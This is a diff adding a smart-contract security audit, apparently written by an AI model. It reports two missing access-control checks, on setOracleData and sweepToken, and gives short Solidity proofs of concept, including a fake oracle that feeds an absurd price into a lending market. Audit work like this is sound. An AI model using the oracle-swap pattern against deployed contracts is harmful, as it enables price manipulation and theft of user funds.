@@ -1,0 +1,45 @@
+Identified access-control issues:
+
+1. **`setOracleData`** — `contracts/SimplePriceOracle.sol` **line 29-31**  
+   **Reason:** This function updates critical price-feed configuration (`oracleData[rToken]`) but has **no access control** (`onlyOwner`/`onlyAdmin`/role check missing).  
+   Any external account can replace oracle sources for markets, which can manipulate `getUnderlyingPrice` and downstream risk checks (collateral/borrow/liquidation).
+
+   **PoC (conceptual):**
+   ```solidity
+   // attacker-controlled oracle
+   contract FakeOracle {
+       function decimals() external pure returns (uint8) { return 8; }
+       function latestRoundData() external pure returns (uint80, int256, uint256, uint256, uint80) {
+           return (1, 1_000_000_000_000e8, 0, block.timestamp, 1); // absurdly high price
+       }
+   }
+
+   // anyone can do this (no auth)
+   simplePriceOracle.setOracleData(address(rToken), oracleChainlink(address(fakeOracle)));
+
+   // now price is attacker-controlled
+   uint p = simplePriceOracle.getUnderlyingPrice(rToken);
+   ```
+   This confirms unauthorized users can change a sensitive protocol parameter.
+
+---
+
+2. **`sweepToken`** — `contracts/RBep20.sol` **line 103-107**  
+   **Reason:** Function performs privileged asset movement (transfers arbitrary non-underlying tokens held by market contract) but has **no caller restriction**.  
+   Even though destination is `admin`, this is still an admin-like operation exposed to everyone (unauthorized execution of privileged transfer action).
+
+   **PoC (conceptual):**
+   ```solidity
+   // assume tokenX (not underlying) was sent to RBep20 by mistake
+   tokenX.transfer(address(rBep20), 1000e18);
+
+   // any attacker / random EOA can trigger sweep
+   rBep20.sweepToken(EIP20NonStandardInterface(address(tokenX)));
+
+   // result: tokenX moved from rBep20 to admin without admin initiating it
+   ```
+   This verifies missing access check on sensitive fund-sweeping action.
+
+---
+
+If you want, I can also provide patched snippets (`onlyAdmin`) for both functions.
